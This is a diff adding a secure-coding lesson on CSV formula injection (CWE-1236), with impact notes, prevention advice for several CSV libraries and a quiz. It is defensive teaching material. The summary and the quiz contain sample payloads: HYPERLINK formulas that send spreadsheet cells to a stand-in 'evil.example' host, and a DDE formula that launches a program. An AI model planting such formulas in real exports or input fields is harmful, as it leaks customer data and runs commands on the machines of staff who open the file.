@@ -1,0 +1,71 @@
+<!--
+  Sources:
+  https://cwe.mitre.org/data/definitions/1236.html (Improper Neutralization of Formula Elements in a CSV File)
+  https://owasp.org/www-community/attacks/CSV_Injection (trigger characters = + - @ tab CR; prefix with ' and quote every field)
+  http://georgemauer.net/2017/10/07/csv-injection.html (George Mauer, "The Absurdly Underestimated Dangers of CSV Injection", 2017)
+  https://github.com/adaltas/node-csv/blob/master/packages/csv-stringify/lib/api/index.js (escape_formulas: prefixes ' to = + @ tab CR,
+    the full-width forms U+FF1D U+FF0B U+FF0D U+FF20, and - unless the field is a number)
+  https://github.com/JoshClose/CsvHelper/blob/master/docs/pages/writing.md ("Spreadsheet formulas": Injection / InjectionCharacters "=@+-\t\r";
+    docs/releases/v34.0.0/migration.md: v33's InjectionOptions = None/Escape/Strip/Exception became Injection = CsvInjection.*)
+  https://openpyxl.readthedocs.io/ (a str cell value that starts with "=" is stored as a formula)
+  Recent CVEs found while searching (Dec 2026, read from vulnerability-database summaries; the advisory sites themselves were not reachable
+  from this session): CVE-2026-89246 (WWBN AVideo comment export), CVE-2026-126289 (NocoDB: collaborators or public-form submitters plant
+  formulas in exports, fixed in 2026.06.1), Thelia before 3.1.2 / 3.2.1 (registration, checkout and newsletter fields),
+  GHSA-xf4v-w5x5-pv79 (Spree customer export, reachable through public registration).
+-->
+# CWE-1236
+order: 46
+name: Improper Neutralization of Formula Elements in a CSV File
+short: CSV Formula Injection
+category: Injection
+
+## Summary
+Lots of applications have an "Export to CSV" button: support tickets, customer lists, orders, audit logs. CSV looks like harmless plain text, but nobody reads it as plain text. People open it in Excel, LibreOffice Calc or Google Sheets, and a spreadsheet treats any cell that starts with `=`, `+`, `-` or `@` as a **formula** and runs it. If a user-controlled value (a name, a ticket subject, a comment) ends up in the file unchanged, the person who submitted it decides what runs on the computer of whoever opens the export.
+
+A walk-through: a customer opens a support ticket with the subject `=HYPERLINK("https://evil.example/?d="&B2&","&C2&","&B3,"Ticket attachment")`. Weeks later, a support manager exports all tickets to CSV and opens the file in Excel. That cell doesn't show the text: it shows a blue link labelled *Ticket attachment*. The formula has already pulled the email addresses from cells `B2`, `C2` and `B3` into the URL, and clicking the link sends them to the attacker. Other payloads fetch a URL as soon as the sheet opens (`=IMAGE(...)` and `=IMPORTXML(...)` in Google Sheets, after it asks for permission), and in older or misconfigured Excel installs Dynamic Data Exchange (`=cmd|' /C calc'!A0`) could start a program.
+
+Correct CSV quoting doesn't help. `"=1+1"`, with quotes, is still a formula once the spreadsheet has removed the quotes. The data is fine inside your application; it only becomes dangerous in the spreadsheet. So, as with XSS, the fix belongs where the output is produced: when you write a text cell that starts with one of the trigger characters, put a single quote `'` in front of it so the spreadsheet shows it as text.
+
+## Impact
+The victim is usually someone trusted, such as an admin, an accountant or a support lead, and the file comes from your own system, so they trust it. A formula can copy other cells of the sheet (often the whole customer list) into a link or a web request, put convincing phishing links into a trusted report, or show misleading values. With legacy features such as DDE or old macro settings it can even run commands. Spreadsheet vendors treat formulas in a file as a feature rather than a bug, so preventing this is up to the application that writes the file.
+
+The attacker only needs a field that ends up in an export, and that is often a field anyone on the internet can fill. Advisories published in 2026 include WWBN AVideo (CVE-2026-89246: comments starting with `=`, `+`, `-` or `@` ran when a video owner or admin opened the comment export), NocoDB (CVE-2026-126289: public form submissions planted formulas in table exports), Thelia (registration, checkout and newsletter fields went straight into back-office exports) and Spree (GHSA-xf4v-w5x5-pv79: the customer export, reachable through public sign-up).
+
+## Prevention
+- Neutralize at export time: if a text cell starts with `=`, `+`, `-`, `@`, a tab or a carriage return (and ideally the full-width forms `＝ ＋ － ＠`), put a single quote `'` in front of it. Apply this to every user-influenced column, including names, emails and free text.
+- Let the CSV library do it where it can: csv-stringify `escape_formulas: true` (Node.js), CsvHelper `InjectionOptions.Escape` (v30–33) or `Injection = CsvInjection.Escape` (v34+) in .NET. Python's `csv`, Go's `encoding/csv`, Java's Commons CSV and most hand-written writers have no such option, so use one small shared helper for every export.
+- Still quote and escape fields properly (`"` doubled, separators and newlines inside quotes): use a real CSV writer, not string concatenation, so a value can't break out of its cell and start a new one.
+- Keep numbers as numbers: escape text fields only, so `-5` stays a number. A real phone number like `+46 70…` or a name like `-Anna-` gets a visible `'`; that is the accepted trade-off.
+- Input validation can't be the main defence: legitimate names, addresses and comments contain `-`, `+`, `=` and `@`. Encode on output, the same way you handle HTML.
+- If you generate `.xlsx` instead, write user data as typed string cells. Check what your library does: openpyxl, for example, stores any string that starts with `=` as a formula.
+
+## Quiz
+Q: Why does a CSV export become dangerous when a customer's name is `=HYPERLINK("https://evil.example/?x="&A2,"Open")`?
+- [ ] CSV files can contain executable macros
+- [x] Spreadsheet programs run any cell that starts with `=` as a formula when the file is opened
+- [ ] The comma inside the value corrupts the file
+> CSV has no code of its own; the risk is the program that opens it. Excel, Calc and Sheets interpret a leading `=` (and `+`, `-`, `@`) as the start of a formula and run it.
+
+Q: The export uses a proper CSV writer that wraps every field in double quotes. Is it protected?
+- [ ] Yes, quoted fields are always treated as text
+- [x] No, the spreadsheet removes the CSV quotes and still runs `=1+1` as a formula
+- [ ] Only if the file is saved with a `.txt` extension
+> CSV quoting only tells the parser where a field begins and ends. Once the quotes are gone the content is evaluated as usual, so you still need to neutralize the leading formula characters.
+
+Q: Which output change is the standard fix?
+- [ ] Remove every `=` from user input when it is saved
+- [ ] HTML-encode every field in the export
+- [x] Put a `'` in front of text cells that start with `=`, `+`, `-`, `@`, tab or CR
+> The leading apostrophe makes the spreadsheet show the value as text. Removing characters on input damages legitimate data and misses the other trigger characters, and HTML encoding means nothing to a spreadsheet.
+
+Q: Why should the prefix be applied to text fields only, not to numeric columns?
+- [x] So that negative numbers like `-5` stay numbers that can be summed
+- [ ] Because numbers can never contain a `-`
+- [ ] Because the apostrophe makes the file invalid CSV
+> A numeric `-5` that your code formats itself can't be a formula, but turning it into `'-5` makes it text. Libraries such as csv-stringify and CsvHelper check the value's type for this reason.
+
+Q: Who is usually the victim of CSV formula injection?
+- [ ] The attacker who typed the payload
+- [ ] The database server that stores the value
+- [x] The staff member who exports the data and opens it in a spreadsheet
+> The payload does nothing inside the application. It runs on the desktop of whoever opens the export, often an administrator with a full customer list in the same sheet.
